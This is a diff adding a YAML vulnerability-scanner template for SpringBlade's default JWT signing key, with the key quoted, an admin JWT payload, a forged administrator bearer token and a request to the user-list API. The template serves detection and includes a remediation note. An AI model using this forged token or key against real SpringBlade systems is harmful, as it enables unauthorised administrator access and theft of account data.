@@ -1,0 +1,121 @@
+Id:
+VulnIde: 'vuln-Tss-5253'
+Name: 'Springblade默认密钥可伪造凭据'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: GET
+    Url: '/api/blade-user/user-list'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:123.0) Gecko/20100101 Firefox/123.0
+      Accept: application/json, text/plain, */*
+      Authorization: Basic c2FiZXI6c2FiZXJfc2VjcmV0
+      Blade-Auth: Bearer eyJ0eXAiOiJKV1QiLCJhbGciOiJIUzUxMiJ9.eyJpc3MiOiJpc3N1c2VyIiwiYXVkIjoiYXVkaWVuY2UiLCJ0ZW5hbnRfaWQiOiIwMDAwMDAiLCJyb2xlX25hbWUiOiJhZG1pbmlzdHJhdG9yIiwicG9zdF9pZCI6IjExMjM1OTg4MTc3Mzg2NzUyMDEiLCJ1c2VyX2lkIjoiMTEyMzU5ODgyMTczODY3NTIwMSIsInJvbGVfaWQiOiIxMTIzNTk4ODE2NzM4Njc1MjAxIiwidXNlcl9uYW1lIjoiYWRtaW4iLCJuaWNrX25hbWUiOiLnrqHnkIblkZgiLCJ0b2tlbl90eXBlIjoiYWNjZXNzX3Rva2VuIiwiZGVwdF9pZCI6IjExMjM1OTg4MTM3Mzg2NzUyMDEiLCJhY2NvdW50IjoiYWRtaW4iLCJjbGllbnRfaWQiOiJzYWJlciJ9.UHWWVEc6oi6Z6_AC5_WcRrKS9fB3aYH7XZxL9_xH-yIoUNeBrFoylXjGEwRY3Dv7GJeFnl5ppu8eOS3YYFqdeQ
+    PostData: |-
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      secret
+      private key
+      BEGIN RSA
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-321'
+CvssScore: '6.5'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Springblade默认密钥可伪造凭据
+  
+  【复现要点（语料节选）】
+  %3Ch2%3ESpringblade默认密钥可伪造凭据%3C/h2%3E
+  %3Ch2%3E默认密钥%3C/h2%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EString SIGN_KEY = "bladexisapowerfulmicroservicearchitectureupgradedandoptimizedfromacommercialproject";
+  %3C/pre%3E
+  %3Ch2%3Epoc%3C/h2%3E
+  %3Cpre class="brush:bash;toolbar:false"%3E{
+   "tenant_id": "000000",
+   "tenant_code":"000000",
+   "user_name": "admin",
+   "role_name": "administrator",
+   "nick_name": "管理员",
+   "account": "admin"
+  }
+  %3C/pre%3E
+  %3Cp%3E在 %3Ca href="https://jwt.io/"%3Ehttps://jwt.io/%3C/a%3E 中填入上面得poc和密钥，即可得到jwt加的凭据%3C/p%3E
+  %3Cp%3E%3Cimg src="https://github.com/wy876/POC/assets/139549762/042c7596-fa3a-4d25-ad0a-3c67d9fcecd8" alt="image"%3E%3C/p%3E
+  %3Ch2%3E构造凭据获取管理员用户账户密码%3C/h2%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EGET /api/blade-user/user-list HTTP/1.1
+  Host: 
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:123.0) Gecko/20100101 Firefox/123.0
+  Accept: application/json, text/plain, */*
+  Accept-Language: zh-CN,zh;q=0.8,zh-TW;q=0.7,zh-HK;q=0.5,en-US;q=0.3,en;q=0.2
+  Accept-Encoding: gzip, deflate
+  Authorization: Basic c2FiZXI6c2FiZXJfc2VjcmV0
+  Blade-Auth: Bearer eyJ0eXAiOiJKV1QiLCJhbGciOiJIUzUxMiJ9.eyJpc3MiOiJpc3N1c2VyIiwiYXVkIjoiYXVkaWVuY2UiLCJ0ZW5hbnRfaWQiOiIwMDAwMDAi
+  
+  【判定依据】响应泄露密钥/敏感算法信息即判定。
+  【语料来源】xsssql（xsssql/aid-8245）
+Solution: |-
+  移除硬编码密钥，改用密钥管理服务；升级 JWT 等实现并校验算法白名单。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=108245
+  https://github.com/wy876/POC/assets/139549762/042c7596-fa3a-4d25-ad0a-3c67d9fcecd8
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Springblade默认密钥可伪造凭据
+    Description: |
+      【语料描述】Springblade默认密钥可伪造凭据
+      
+      【复现要点（语料节选）】
+      %3Ch2%3ESpringblade默认密钥可伪造凭据%3C/h2%3E
+      %3Ch2%3E默认密钥%3C/h2%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EString SIGN_KEY = "bladexisapowerfulmicroservicearchitectureupgradedandoptimizedfromacommercialproject";
+      %3C/pre%3E
+      %3Ch2%3Epoc%3C/h2%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E{
+       "tenant_id": "000000",
+       "tenant_code":"000000",
+       "user_name": "admin",
+       "role_name": "administrator",
+       "nick_name": "管理员",
+       "account": "admin"
+      }
+      %3C/pre%3E
+      %3Cp%3E在 %3Ca href="https://jwt.io/"%3Ehttps://jwt.io/%3C/a%3E 中填入上面得poc和密钥，即可得到jwt加的凭据%3C/p%3E
+      %3Cp%3E%3Cimg src="https://github.com/wy876/POC/assets/139549762/042c7596-fa3a-4d25-ad0a-3c67d9fcecd8" alt="image"%3E%3C/p%3E
+      %3Ch2%3E构造凭据获取管理员用户账户密码%3C/h2%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EGET /api/blade-user/user-list HTTP/1.1
+      Host: 
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:123.0) Gecko/20100101 Firefox/123.0
+      Accept: application/json, text/plain, */*
+      Accept-Language: zh-CN,zh;q=0.8,zh-TW;q=0.7,zh-HK;q=0.5,en-US;q=0.3,en;q=0.2
+      Accept-Encoding: gzip, deflate
+      Authorization: Basic c2FiZXI6c2FiZXJfc2VjcmV0
+      Blade-Auth: Bearer eyJ0eXAiOiJKV1QiLCJhbGciOiJIUzUxMiJ9.eyJpc3MiOiJpc3N1c2VyIiwiYXVkIjoiYXVkaWVuY2UiLCJ0ZW5hbnRfaWQiOiIwMDAwMDAi
+      
+      【判定依据】响应泄露密钥/敏感算法信息即判定。
+      【语料来源】xsssql（xsssql/aid-8245）
+    Solution: |
+      移除硬编码密钥，改用密钥管理服务；升级 JWT 等实现并校验算法白名单。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Hardcoded Cryptographic Key (xsssql aid-8245)
+    Description: |
+      [Corpus] Hardcoded Cryptographic Key in the component described by the article (aid-8245). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Remove hardcoded keys and use a key management service; upgrade JWT implementations and enforce algorithm allowlists.
+    AffectedProducts: ""
